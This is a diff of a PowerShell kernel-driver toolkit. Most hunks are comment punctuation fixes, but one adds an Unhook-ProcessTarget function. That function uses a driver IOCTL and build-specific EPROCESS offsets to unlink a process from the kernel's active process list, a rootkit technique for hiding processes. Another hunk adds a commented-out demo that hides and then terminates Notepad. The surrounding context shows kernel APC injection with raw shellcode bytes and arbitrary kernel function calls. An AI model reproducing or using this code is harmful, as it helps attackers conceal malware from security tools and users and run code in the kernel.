@@ -1751,7 +1751,7 @@ public static class NtH {}
     $n = $Values.Length
     if ($n -gt 12) { throw "Max 12 params, got $n" }
 
-    # LdrGetDllHandle — UNICODE_STRING
+    # LdrGetDllHandle - UNICODE_STRING
     $bp = [IntPtr]::Zero; $us = [IntPtr]::Zero
     try {
         $db = [Text.Encoding]::Unicode.GetBytes($Dll)
@@ -1770,7 +1770,7 @@ public static class NtH {}
         $p = [IntPtr]($base.ToInt64() + $Rva)
     }
     else {
-        # LdrGetProcedureAddress — ANSI_STRING
+        # LdrGetProcedureAddress - ANSI_STRING
         $fp = [IntPtr]::Zero; $as = [IntPtr]::Zero
         try {
             $fb = [Text.Encoding]::ASCII.GetBytes($Function)
@@ -2186,6 +2186,88 @@ function Get-ProcessEprocess {
             ProcessId       = $ProcessId
             EprocessAddress = $eprocess
             Status          = $status
+        }
+    }
+    finally {
+        Release-IntPtr $inOutPtr -Method Auto
+    }
+}
+
+# IOCTL_UNLINK_EPROCESS (0x81C -> 0x222070) | Size: 24 bytes
+function Unhook-ProcessTarget {
+    [CmdletBinding(DefaultParameterSetName = 'ByEprocess')]
+    param(
+        [Parameter(Mandatory)]
+        [IntPtr]$Handle,
+
+        [Parameter(Mandatory, ParameterSetName = 'ByEprocess')]
+        [Int64]$EprocessAddress,
+
+        [Parameter(Mandatory, ParameterSetName = 'ByPid')]
+        [UInt32]$TargetPid,
+
+        [Parameter(Mandatory, ParameterSetName = 'ByHandle')]
+        [IntPtr]$ProcessHandle,
+
+        [Int64]$ActiveProcessLinksOffset = 0
+    )
+
+    Assert-KernelHandle $Handle
+
+    if ($ActiveProcessLinksOffset -le 0) {
+        $build = [int](Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion').CurrentBuildNumber
+        $ActiveProcessLinksOffset = switch ($build) {
+            { $_ -ge 26100 }                  { 0x1D8 }
+            { $_ -ge 18363 -and $_ -le 22631 } { 0x448 }
+            { $_ -in 18362 }                   { 0x2F0 }
+            { $_ -ge 15063 -and $_ -le 17763 } { 0x2E8 }
+            { $_ -ge 10240 -and $_ -le 14393 } { 0x2F0 }
+            default                            { 0x448 }
+        }
+    }
+
+    [UInt32]$mode = 0
+    [UInt32]$pidVal = 0
+    [Int64]$eprocVal = 0
+    [Int64]$procHandleVal = 0
+
+    switch ($PSCmdlet.ParameterSetName) {
+        'ByEprocess' {
+            if ($EprocessAddress -eq 0) { throw "EprocessAddress cannot be 0." }
+            $mode = 0
+            $eprocVal = $EprocessAddress
+        }
+        'ByPid' {
+            if ($TargetPid -eq 0) { throw "TargetPid cannot be 0." }
+            $mode = 1
+            $pidVal = $TargetPid
+        }
+        'ByHandle' {
+            if ($ProcessHandle -eq [IntPtr]::Zero) { throw "ProcessHandle cannot be Zero." }
+            $mode = 2
+            $procHandleVal = $ProcessHandle.ToInt64()
+        }
+    }
+
+    $structSize = 40
+    $inOutPtr   = Set-IntPtr -Size $structSize -TypeSize ([UInt32], [UInt32], [Int64], [Int64], [Int64], [Int32], [UInt32]) -Values (
+        $mode,
+        $pidVal,
+        $eprocVal,
+        $procHandleVal,
+        $ActiveProcessLinksOffset,
+        [Int32]0,
+        [UInt32]0
+    )
+
+    try {
+        $status         = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222070 -InOutPtr $inOutPtr -InputSize $structSize -OutputSize $structSize
+        $internalStatus = [Int32][Marshal]::ReadInt32($inOutPtr, 32)
+
+        [PSCustomObject]@{
+            Mode                     = $PSCmdlet.ParameterSetName
+            InternalStatus           = '0x{0:X8}' -f ([UInt32]$internalStatus)
+            Status                   = $status
         }
     }
     finally {
@@ -3280,7 +3362,7 @@ function Inject-ThreadApc {
     if ($codePage -eq 0) { Write-Error "MmAllocateIndependentPages (code) failed"; return }
     Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmspVA -Args @($codePage, 0x1000L, 0x04L) | Out-Null
 
-    # Data page (RW — stays writable for return value write-back)
+    # Data page (RW - stays writable for return value write-back)
     $dataPage = (Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmaipVA -Args @(0x1000L, 0xFFFFFFFFL)).ReturnValue
     if ($dataPage -eq 0) {
         Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $mmfipVA -Args @($codePage, 0x1000L) | Out-Null
@@ -3291,7 +3373,7 @@ function Inject-ThreadApc {
     # KernelRoutine stub (ret)
     Write-KernelVaMemory -Handle $Handle -TargetVA $codePage -Bytes @(0xC3) | Out-Null
 
-    # NormalRoutine stub — reads param struct at rcx, calls [rcx+0] with up to 12 args
+    # NormalRoutine stub - reads param struct at rcx, calls [rcx+0] with up to 12 args
     Write-KernelVaMemory -Handle $Handle -TargetVA ($codePage + 0x100) -Bytes @(
         0x55, 0x48,0x8B,0xE9, 0x48,0x83,0xEC,0x60,
         0x48,0x8B,0x4D,0x08, 0x48,0x8B,0x55,0x10, 0x4C,0x8B,0x45,0x18, 0x4C,0x8B,0x4D,0x20,
@@ -4570,7 +4652,7 @@ function Get-SyscallMap {
         Returns @{ [int]SyscallIndex = [string]FunctionName }
     .PARAMETER Shadow
         Parse win32u.dll instead of ntdll.dll (for Shadow SSDT names).
-        Shadow syscall numbers encode as 0x1xxx — the table index is (number & 0xFFF).
+        Shadow syscall numbers encode as 0x1xxx - the table index is (number & 0xFFF).
     .EXAMPLE
         $map = Get-SyscallMap
         $map[0]   # - 'NtAccessCheck'
@@ -4678,7 +4760,7 @@ function Get-SyscallMap {
             # Extract syscall number (DWORD at stub offset +4)
             $syscallNum = [BitConverter]::ToInt32($FileByteArray, $off + 4)
 
-            # Shadow syscalls are 0x1xxx — the table index is the lower 12 bits
+            # Shadow syscalls are 0x1xxx - the table index is the lower 12 bits
             $index = if ($Shadow) { $syscallNum -band 0xFFF } else { $syscallNum }
 
             $map[$index] = $name
@@ -4694,7 +4776,7 @@ function Get-SyscallMap {
 function Enum-SsdtTable {
     <#
     .SYNOPSIS
-        Enumerates the SSDT (System Service Descriptor Table) — ntoskrnl service table.
+        Enumerates the SSDT (System Service Descriptor Table) - ntoskrnl service table.
     .DESCRIPTION
         Resolves KeServiceDescriptorTable via PDB symbol, walks all entries,
         decodes each (relative offset >> 4 for function RVA, low 4 bits = stack param count),
@@ -4843,7 +4925,7 @@ function Enum-ShadowSsdtTable {
     # --- Read Shadow table base pointer ---
     $ShadowTableBase = Read-KernelInt64Safe -Handle $Handle -VA $ShadowDescriptor
     if ($ShadowTableBase -eq 0) {
-        throw "Shadow SSDT base is NULL — win32k may not be mapped (need a GUI session / csrss context)."
+        throw "Shadow SSDT base is NULL - win32k may not be mapped (need a GUI session / csrss context)."
     }
 
     # --- Read entry count (offset +0x10 within the descriptor) ---
@@ -7745,8 +7827,28 @@ try {
     $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
     $ntBase = [Int64]$ntMod.ImageBase
 
-    Resolve-SsdtTable -Handle $hFile -Table SSDT |
-        Format-Table -Property Index,RVA,PDB,FunctionVA,StackParams,Module,Name,Base,Sub -AutoSize
+    #Resolve-SsdtTable -Handle $hFile -Table SSDT |
+    #    Format-Table -Property Index,RVA,PDB,FunctionVA,StackParams,Module,Name,Base,Sub -AutoSize
+
+    # Unhook Notepad process from ActiveList
+    <#
+    $ProcObj = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
+    $ProcID  = $ProcObj.ID
+    $hProc   = $ProcObj.Handle
+    Start-Sleep -Milliseconds 500
+
+    Unhook-ProcessTarget -Handle $hFile -TargetPid $ProcID -ActiveProcessLinksOffset $linksOff | Out-Null
+    $ProcList = @((Get-ProcessList -Handle $hFile -Source ActiveLinks).Processes | Where-Object PID -eq $ProcID)
+    "Is Process Exist  Status : {0}" -f ($ProcList.Count -gt 0)
+
+    # Nt call vs User call, 0 True vs 0 False
+    $ProcGone = (Invoke-NtCall `
+        -Dll ntdll.dll `
+        -Function ZwTerminateProcess `
+        -Values @($hProc, 0L) `
+        -Return Int32) -ge 0
+    "Process Terminate Status : {0}" -f $ProcGone
+    #>
 
     # Terminate test Notepad process via PsTerminateProcess
     <#
